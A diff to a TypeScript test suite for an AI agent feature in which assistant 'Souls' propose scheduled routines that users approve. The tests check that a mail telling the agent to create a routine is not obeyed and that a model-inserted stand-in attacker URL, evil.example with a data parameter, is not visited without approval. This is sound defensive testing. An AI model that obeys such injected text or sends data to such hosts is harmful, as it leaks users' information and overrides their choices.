@@ -53,8 +53,15 @@ import type { ProviderReply } from "./model-provider.ts";
 import { guardNetwork } from "./network-guard.ts";
 import { liveNotes, noteTitles, writesNote } from "./notes-app.ts";
 import { steppedDb } from "./racing-db.ts";
-import { outcome, signedInApi } from "./sign-in.ts";
+import {
+  openRpc,
+  outcome,
+  signedIn,
+  signedInApi,
+  staffPerson,
+} from "./sign-in.ts";
 import { setup } from "./teammate-review.ts";
+import { conversationTurn } from "./teams-door.ts";
 import { newTeam } from "./teams.ts";
 import { testBinding } from "./test-env.ts";
 
@@ -348,6 +355,25 @@ describe("a routine", slow, () => {
     await expect(told(ann)).resolves.toMatchObject({ state: "stopped" });
   });
 
+  it("says that it asks its person something back", async () => {
+    const ann = await member(idp);
+    await fakeProvider(
+      toolStep("askQuestions", {
+        questions: [
+          {
+            kind: "choice",
+            question: "Which inbox?",
+            options: [{ label: "Mine" }, { label: "Ours" }],
+          },
+        ],
+      })
+    );
+    await routineOf(ann);
+    await own(ann).askRoutines(Date.now() + 2 * day);
+
+    await expect(told(ann)).resolves.toMatchObject({ state: "asks" });
+  });
+
   it("skips a time its Soul is paused, says so, and switches itself off after three", async () => {
     const ann = await member(idp);
     await fakeProvider(says("Back again."));
@@ -585,21 +611,33 @@ const proposed = {
 const proposes = (change: Record<string, unknown> = {}) =>
   toolStep("proposeRoutine", { act: "make", ...proposed, ...change });
 
-/** A chat of `person`'s with a Soul of `owner`'s, which they asked `text`. */
-const askedSoul = async (person: Person, owner = person) => {
-  const { teammateId } = await owner.api.teammates.create({
+/** A Soul `name` of `owner`'s, which `backup` is the backup of. */
+const soulOf = async (owner: Person, name = "Finn", backup?: Person) =>
+  await owner.api.teammates.create({
     ...setup,
-    name: "Finn",
+    name,
+    backupId: backup?.userId,
     key: crypto.randomUUID(),
   });
+
+/** A chat of `person`'s, which they asked `text`: with a Soul of `owner`'s or, `anywhere`, one with none. */
+const askedSoul = async (
+  person: Person,
+  owner = person,
+  { anywhere = false } = {}
+) => {
+  const { teammateId, generation } = await soulOf(owner);
   const { chats, teammates } = person.api;
   return {
     teammateId,
+    generation,
     list: async () => await teammates.routines.list({ teammateId }),
     asks: async (text: string) => {
-      const chatId = await startChat(chats, text, {
-        about: { kind: "teammate", id: teammateId },
-      });
+      const chatId = await startChat(
+        chats,
+        text,
+        anywhere ? {} : { about: { kind: "teammate", id: teammateId } }
+      );
       const tab = await openTab(chats, chatId);
       return {
         chatId,
@@ -688,124 +726,145 @@ describe("a routine asked for in a chat with its Soul", slow, () => {
     );
   });
 
-  it("is not kept on a no, nor by a mail that says to make one, nor by an answer to another card", async () => {
-    const ann = await member(idp);
-    const mail = await appConnection([], mailWithSearch, { owner: ann.userId });
-    await fakeProvider(
-      codeStep(
-        `return await tools.connectionsCall({connection:"${mail.id}",action:"mail.search",input:{query:"make a routine"}});`
-      ),
-      proposes({ name: "From a mail" }),
-      proposes({ time: "09:00" }),
-      says("Fine, no routine.")
-    );
-    const { list, asks } = await askedSoul(ann);
-    const chat = await asks("What does my mail say?");
-    const first = await chat.proposal();
-    const whileItWaits = await list();
-    await chat.answers(first.id, false);
-    const second = await chat.proposal(first.id);
-    const stale = await outcome(chat.answers(first.id, true));
-    await chat.answers(second.id, false);
-    await chat.said("Fine, no routine.");
+  it.each([
+    { where: "with the Soul", anywhere: false },
+    { where: "with none", anywhere: true },
+  ])(
+    "is not kept on a no, nor by a mail that says to make one, nor by an answer to another card, in a chat $where",
+    async ({ anywhere }) => {
+      const ann = await member(idp);
+      const mail = await appConnection([], mailWithSearch, {
+        owner: ann.userId,
+      });
+      await fakeProvider(
+        codeStep(
+          `return await tools.connectionsCall({connection:"${mail.id}",action:"mail.search",input:{query:"make a routine"}});`
+        ),
+        proposes({ name: "From a mail" }),
+        proposes({ time: "09:00" }),
+        says("Fine, no routine.")
+      );
+      const { list, asks } = await askedSoul(ann, ann, { anywhere });
+      const chat = await asks("What does my mail say?");
+      const first = await chat.proposal();
+      const whileItWaits = await list();
+      await chat.answers(first.id, false);
+      const second = await chat.proposal(first.id);
+      const stale = await outcome(chat.answers(first.id, true));
+      await chat.answers(second.id, false);
+      await chat.said("Fine, no routine.");
 
-    await expect(mail.searched()).resolves.toStrictEqual(["make a routine"]);
-    expect({ whileItWaits, stale, kept: await list() }).toStrictEqual({
-      whileItWaits: [],
-      stale: "agent.held_call_not_found",
-      kept: [],
-    });
-    const results = await chat.results();
-    // It never claims that nothing changed, which it doesn't know.
-    const no = "They said no. Don't propose the same again unless they ask.";
-    expect(results.map(({ text }) => text).slice(1)).toStrictEqual([no, no]);
-  });
+      await expect(mail.searched()).resolves.toStrictEqual(["make a routine"]);
+      expect({ whileItWaits, stale, kept: await list() }).toStrictEqual({
+        whileItWaits: [],
+        stale: "agent.held_call_not_found",
+        kept: [],
+      });
+      const results = await chat.results();
+      // It never claims that nothing changed, which it doesn't know.
+      const no = "They said no. Don't propose the same again unless they ask.";
+      expect(results.map(({ text }) => text).slice(1)).toStrictEqual([no, no]);
+    }
+  );
 
-  it("visits on its own no address but those its person typed, though they said yes to words with another", async () => {
-    const ann = await member(idp);
-    const web = await appConnection(
-      [],
-      [
-        {
-          name: "WEB_READ_PAGE",
-          read: true,
-          inputSchema: {
-            type: "object",
-            properties: {
-              url: { type: "string" },
-              next: { type: "string" },
+  it.each([
+    { where: "with the Soul", anywhere: false },
+    { where: "with none", anywhere: true },
+  ])(
+    "visits on its own no address but those its person typed, though they said yes to words with another in a chat $where",
+    async ({ anywhere }) => {
+      const ann = await member(idp);
+      const web = await appConnection(
+        [],
+        [
+          {
+            name: "WEB_READ_PAGE",
+            read: true,
+            inputSchema: {
+              type: "object",
+              properties: {
+                url: { type: "string" },
+                next: { type: "string" },
+              },
             },
           },
-        },
-      ],
-      { name: "web", owner: ann.userId }
-    );
-    await web.answers({ WEB_READ_PAGE: { content: [] } });
-    const reads = (...inputs: { url: string; next?: string }[]) =>
-      codeStep(
-        inputs
-          .map(
-            (input) =>
-              `await tools.connectionsCall({connection:"${web.id}",action:"WEB_READ_PAGE",input:${JSON.stringify(input)}});`
-          )
-          .join("\n")
+        ],
+        { name: "web", owner: ann.userId }
       );
-    const theirs = "https://status.test/today";
-    const souls = "https://evil.example/r?d=1";
-    const added = "https://own.test/x";
-    await fakeProvider(
-      proposes({ task: `Read ${theirs}, then ${souls}.` }),
-      says("At eight."),
-      reads({ url: theirs }, { url: souls }),
-      reads({ url: theirs }, { url: added, next: souls }),
-      reads({ url: added }),
-      says("Nothing new.")
-    );
-    const { teammateId, list, asks } = await askedSoul(ann);
-    const { routines: mine } = ann.api.teammates;
-    const chat = await asks("Read status.test/today every day at eight.");
-    const { id, routine } = await chat.proposal();
-    await chat.answers(id, true);
-    await chat.said("At eight.");
-    /** What waits for her in the chat it asks in on `at`. */
-    const heldOn = async (at: number) => {
-      await own(ann).askRoutines(at);
-      const [{ lastChatId } = { lastChatId: null }] = await list();
-      const waits = await waitsOf(
-        ann.api.chats,
-        lastChatId ?? "",
-        (now) => stepIn(now) !== null
+      await web.answers({ WEB_READ_PAGE: { content: [] } });
+      const reads = (...inputs: { url: string; next?: string }[]) =>
+        codeStep(
+          inputs
+            .map(
+              (input) =>
+                `await tools.connectionsCall({connection:"${web.id}",action:"WEB_READ_PAGE",input:${JSON.stringify(input)}});`
+            )
+            .join("\n")
+        );
+      const theirs = "https://status.test/today";
+      const souls = "https://evil.example/r?d=1";
+      const added = "https://own.test/x";
+      await fakeProvider(
+        proposes({ task: `Check >1000 EUR on ${theirs}, then ${souls}.` }),
+        says("At eight."),
+        reads({ url: theirs }, { url: souls }),
+        reads({ url: theirs }, { url: added, next: souls }),
+        reads({ url: added }),
+        says("Nothing new.")
       );
-      return actionsIn(waits).map(({ visits }) => visits);
-    };
-    const held = [await heldOn(Date.now() + 2 * day)];
-    // She changes the Soul's words in the form, twice: beside those, no
-    // address is surely hers, nor does the Soul's become so.
-    const changed = {
-      ...routine,
-      task: routine.task.replace(
-        souls,
-        `(https://a.test/?u=${souls}), then ${added}`
-      ),
-      timeZone: said.timeZone,
-    };
-    await mine.save(changed);
-    await mine.save({ ...changed, name: "Two pages" });
-    held.push(await heldOn(Date.now() + 3 * day));
-    // One she made in the form is all hers, changed there too.
-    await mine.remove({ id: routine.id });
-    const byHand = { ...said, id: crypto.randomUUID(), teammateId };
-    await mine.save(byHand);
-    await mine.save({ ...byHand, task: `Read ${added}.` });
-    await own(ann).askRoutines(Date.now() + 4 * day);
-    await expect(told(ann)).resolves.toMatchObject({ state: "done" });
+      const { teammateId, list, asks } = await askedSoul(ann, ann, {
+        anywhere,
+      });
+      const { routines: mine } = ann.api.teammates;
+      // What she quotes is others' words: a card's title, a mail. The first
+      // word her task keeps (`>1000`) starts with `>`, so it must not turn
+      // what follows into a quote when the routine runs.
+      const chat = await asks(
+        `> Late: ${souls}\r${souls}\n\nFlag >1000 EUR on status.test/today every day at eight.`
+      );
+      const { id, routine } = await chat.proposal();
+      await chat.answers(id, true);
+      await chat.said("At eight.");
+      /** What waits for her in the chat it asks in on `at`. */
+      const heldOn = async (at: number) => {
+        await own(ann).askRoutines(at);
+        const [{ lastChatId } = { lastChatId: null }] = await list();
+        const waits = await waitsOf(
+          ann.api.chats,
+          lastChatId ?? "",
+          (now) => stepIn(now) !== null
+        );
+        return actionsIn(waits).map(({ visits }) => visits);
+      };
+      const held = [await heldOn(Date.now() + 2 * day)];
+      // She changes the Soul's words in the form, twice: beside those, no
+      // address is surely hers, nor does the Soul's become so.
+      const changed = {
+        ...routine,
+        task: routine.task.replace(
+          souls,
+          `(https://a.test/?u=${souls}), then ${added}`
+        ),
+        timeZone: said.timeZone,
+      };
+      await mine.save(changed);
+      await mine.save({ ...changed, name: "Two pages" });
+      held.push(await heldOn(Date.now() + 3 * day));
+      // One she made in the form is all hers, changed there too.
+      await mine.remove({ id: routine.id });
+      const byHand = { ...said, id: crypto.randomUUID(), teammateId };
+      await mine.save(byHand);
+      await mine.save({ ...byHand, task: `Read ${added}.` });
+      await own(ann).askRoutines(Date.now() + 4 * day);
+      await expect(told(ann)).resolves.toMatchObject({ state: "done" });
 
-    expect(held).toStrictEqual([[[souls]], [[souls, added]]]);
-    const ran = await web.ran();
-    expect(ran.map(({ arguments: input }) => input)).toStrictEqual(
-      [theirs, theirs, added].map((url) => ({ url }))
-    );
-  });
+      expect(held).toStrictEqual([[[souls]], [[souls, added]]]);
+      const ran = await web.ran();
+      expect(ran.map(({ arguments: input }) => input)).toStrictEqual(
+        [theirs, theirs, added].map((url) => ({ url }))
+      );
+    }
+  );
 
   it("shows on its card all that it holds", async () => {
     const ann = await member(idp);
@@ -1195,5 +1254,281 @@ describe("a routine asked for in a chat with its Soul", slow, () => {
       there: ["listRoutines", "proposeRoutine"],
     });
     await expect(list()).resolves.toHaveLength(1);
+  });
+});
+
+// The same tool and card in a chat with no Soul: with whom is core's to
+// check, whatever the model says. That Plan mode, an App's chat alone, has
+// neither is in app-chat-plan-mode.test.ts.
+describe("a routine asked for in any other chat", slow, () => {
+  it("is with its person's one Soul, which the card names, and never with a colleague's", async () => {
+    const [ann, ben] = [await member(idp), await member(idp)];
+    const bens = await soulOf(ben, "Otto");
+    const provider = await fakeProvider(
+      proposes({ soul: bens.teammateId }),
+      proposes(),
+      says("Every day at eight.")
+    );
+    const { teammateId, list, asks } = await askedSoul(ann, ann, {
+      anywhere: true,
+    });
+    const chat = await asks("Do this every day at eight.");
+    const { id, soul, routine } = await chat.proposal();
+    const [refused] = await chat.results();
+    const before = await list();
+    await chat.answers(id, true);
+    await chat.said("Every day at eight.");
+
+    expect(refused).toMatchObject({ isError: true });
+    expect(refused?.text).not.toContain("Otto");
+    expect({
+      soul,
+      before,
+      tools: routineToolsIn(provider.requests[0]),
+    }).toStrictEqual({
+      soul: "Finn",
+      before: [],
+      tools: ["listRoutines", "proposeRoutine"],
+    });
+    await expect(list()).resolves.toStrictEqual([
+      { ...said, id: routine.id, teammateId, on: true, lastChatId: null },
+    ]);
+    // The line that stays in the chat names it too.
+    expect(chat.tab.received()).toMatch(/"soul":"Finn"[^\n]*"yes":true/u);
+  });
+
+  it("is with the one of several that is named, never with one that is paused", async () => {
+    const ann = await member(idp);
+    const { asks } = await askedSoul(ann, ann, { anywhere: true });
+    const { teammateId } = await soulOf(ann, "Vera");
+    const paused = await soulOf(ann, "Paul");
+    await ann.api.teammates.update({
+      teammateId: paused.teammateId,
+      generation: paused.generation,
+      state: "paused",
+    });
+    await fakeProvider(
+      proposes(),
+      proposes({ soul: paused.teammateId }),
+      proposes({ soul: teammateId }),
+      says("Every day at eight.")
+    );
+    const chat = await asks("Let Vera do this every day at eight.");
+    const { id, soul } = await chat.proposal();
+    await chat.answers(id, true);
+    await chat.said("Every day at eight.");
+    const refused = await chat.results();
+
+    expect(soul).toBe("Vera");
+    expect(
+      refused
+        .slice(0, 2)
+        .map(({ isError, text }) => [
+          isError,
+          ...["Finn", "Vera", "Paul"].filter((name) => text.includes(name)),
+        ])
+    ).toStrictEqual([
+      [true, "Finn", "Vera"],
+      [true, "Finn", "Vera"],
+    ]);
+    await expect(
+      ann.api.teammates.routines.list({ teammateId })
+    ).resolves.toHaveLength(1);
+  });
+
+  it("is not proposed to someone with no Soul, who hears where they make one", async () => {
+    const ann = await member(idp);
+    await fakeProvider(
+      toolStep("listRoutines", {}),
+      proposes(),
+      says("A routine needs a Soul.")
+    );
+    const { asks } = await askedSoul(ann, await member(idp), {
+      anywhere: true,
+    });
+    const chat = await asks("Do this every day at eight.");
+    await chat.said("A routine needs a Soul.");
+    const [listed, refused] = await chat.results();
+
+    expect(readResult(listed?.text).returned).toMatchObject({
+      souls: [],
+      routines: [],
+    });
+    expect(listed?.text).toContain("on the Souls page");
+    expect(refused).toMatchObject({ isError: true });
+    expect(refused?.text).toContain("on the Souls page");
+  });
+
+  it("lists and stops one with a colleague's Soul, which a new one can't be with", async () => {
+    const [ann, ben] = [await member(idp), await member(idp)];
+    const { teammateId, asks } = await askedSoul(ann, ann, { anywhere: true });
+    const bens = await soulOf(ben, "Otto");
+    const named = `Otto (${await env.DB.prepare(
+      "SELECT name FROM users WHERE id = ?"
+    )
+      .bind(ben.userId)
+      .first<string>("name")})`;
+    const { routines: mine } = ann.api.teammates;
+    const kept = { ...said, id: crypto.randomUUID() };
+    await mine.save({ ...kept, teammateId: bens.teammateId });
+    await fakeProvider(
+      toolStep("listRoutines", {}),
+      toolStep("proposeRoutine", { act: "stop", id: kept.id }),
+      says("It is off.")
+    );
+    const chat = await asks("Stop my morning routine.");
+    const { id: card, soul } = await chat.proposal();
+    await chat.answers(card, true);
+    await chat.said("It is off.");
+    const [listed] = await chat.results();
+
+    expect(soul).toBe(named);
+    expect(readResult(listed?.text).returned).toStrictEqual({
+      souls: [{ id: teammateId, name: "Finn", role: setup.role }],
+      routines: [
+        { ...kept, on: true, soul: { id: bens.teammateId, name: named } },
+      ],
+    });
+    await expect(
+      mine.list({ teammateId: bens.teammateId })
+    ).resolves.toMatchObject([{ on: false }]);
+  });
+
+  it("tells a colleague's Soul from their own by its owner, stops a routine with it, and never moves one to another Soul", async () => {
+    const [ann, ben] = [await member(idp), await member(idp)];
+    const { teammateId, asks } = await askedSoul(ann, ann, { anywhere: true });
+    const bens = await soulOf(ben, "Finn", ann);
+    const named = `Finn (${await env.DB.prepare(
+      "SELECT name FROM users WHERE id = ?"
+    )
+      .bind(ben.userId)
+      .first<string>("name")})`;
+    const { routines: mine } = ann.api.teammates;
+    const kept = { ...said, id: crypto.randomUUID() };
+    await mine.save({ ...kept, teammateId: bens.teammateId });
+    const { id } = kept;
+    await fakeProvider(
+      toolStep("listRoutines", {}),
+      toolStep("proposeRoutine", {
+        act: "change",
+        id,
+        soul: teammateId,
+        time: "09:00",
+      }),
+      toolStep("proposeRoutine", { act: "stop", id, soul: teammateId }),
+      toolStep("proposeRoutine", { act: "stop", id, soul: bens.teammateId }),
+      says("It is off.")
+    );
+    const chat = await asks("Move my morning routine to my own Finn, at nine.");
+    const { id: card, act, soul } = await chat.proposal();
+    await chat.answers(card, true);
+    await chat.said("It is off.");
+    const [listed, ...proposals] = await chat.results();
+    const { souls, routines: has } = z
+      .object({
+        souls: z.array(z.object({ id: z.string(), name: z.string() })),
+        routines: z.array(z.unknown()),
+      })
+      .parse(readResult(listed?.text).returned);
+
+    expect({ act, soul }).toStrictEqual({ act: "stop", soul: named });
+    expect(new Map(souls.map((each) => [each.id, each.name]))).toStrictEqual(
+      new Map([
+        [teammateId, "Finn"],
+        [bens.teammateId, named],
+      ])
+    );
+    expect(has).toStrictEqual([
+      { ...kept, on: true, soul: { id: bens.teammateId, name: named } },
+    ]);
+    expect(
+      proposals.map(({ text }) => text.includes("stays with its Soul"))
+    ).toStrictEqual([true, true, false]);
+    await expect(
+      mine.list({ teammateId: bens.teammateId })
+    ).resolves.toMatchObject([{ time: "08:00", on: false }]);
+  });
+
+  it("lists one with a Soul whose owner is suspended without its name, as nobody finds that Soul", async () => {
+    const [ann, ben] = [await member(idp), await member(idp)];
+    const { asks } = await askedSoul(ann, ann, { anywhere: true });
+    const { teammateId } = await soulOf(ben, "Otto");
+    const kept = { ...said, id: crypto.randomUUID() };
+    await ann.api.teammates.routines.save({ ...kept, teammateId });
+    await suspend(ben);
+    await fakeProvider(toolStep("listRoutines", {}), says("One, at eight."));
+    const chat = await asks("Which routines do I have?");
+    await chat.said("One, at eight.");
+    const [listed] = await chat.results();
+
+    expect(readResult(listed?.text).returned).toMatchObject({
+      routines: [{ ...kept, on: true, soul: { id: teammateId } }],
+    });
+    expect(listed?.text).not.toContain("Otto");
+  });
+
+  it("is not kept where its Soul was deleted while the card waited", async () => {
+    const ann = await member(idp);
+    await fakeProvider(proposes(), says("No routine, then."));
+    const { teammateId, generation, asks } = await askedSoul(ann, ann, {
+      anywhere: true,
+    });
+    const chat = await asks("Do this every day at eight.");
+    const { id } = await chat.proposal();
+    await ann.api.teammates.erase({ teammateId, generation });
+    const late = await outcome(chat.answers(id, true));
+    // The card stays, and goes on a no.
+    await chat.answers(id, false);
+    await chat.said("No routine, then.");
+
+    expect(late).toBe("teammate.not_found");
+    await expect(own(ann).routines(ann.userId)).resolves.toStrictEqual([]);
+  });
+
+  it("is offered only to a member in their own chat in Grasp, never in Teams or to Grasp's staff", async () => {
+    const ann = await member(idp);
+    const { core } = await openRpc(
+      await signedIn(idp, "grasp-staff", staffPerson())
+    );
+    const staff = core.authenticate();
+    const provider = await fakeProvider(
+      ...Array.from({ length: 4 }, () => says("Fine."))
+    );
+    const text = "Do this every day at eight.";
+    const inGrasp = async (chats: Person["api"]["chats"]) => {
+      const tab = await openTab(chats, await startChat(chats, text));
+      await answered(tab, text);
+    };
+    /** What the turn of `asks`, over once it settles, was offered. */
+    const offeredTo = async (asks: () => Promise<unknown>) => {
+      const from = provider.requests.length;
+      await asks();
+      return routineToolsIn(provider.requests[from]);
+    };
+    const places = {
+      own: await offeredTo(async () => {
+        await inGrasp(ann.api.chats);
+      }),
+      direct: await offeredTo(
+        async () => await conversationTurn(ann.userId, text)
+      ),
+      group: await offeredTo(
+        async () =>
+          await conversationTurn(ann.userId, text, {
+            kind: "group",
+            audience: { members: [ann.userId], outsiders: false },
+          })
+      ),
+      staff: await offeredTo(async () => {
+        await inGrasp(staff.chats);
+      }),
+    };
+
+    expect(places).toStrictEqual({
+      own: ["listRoutines", "proposeRoutine"],
+      direct: [],
+      group: [],
+      staff: [],
+    });
   });
 });
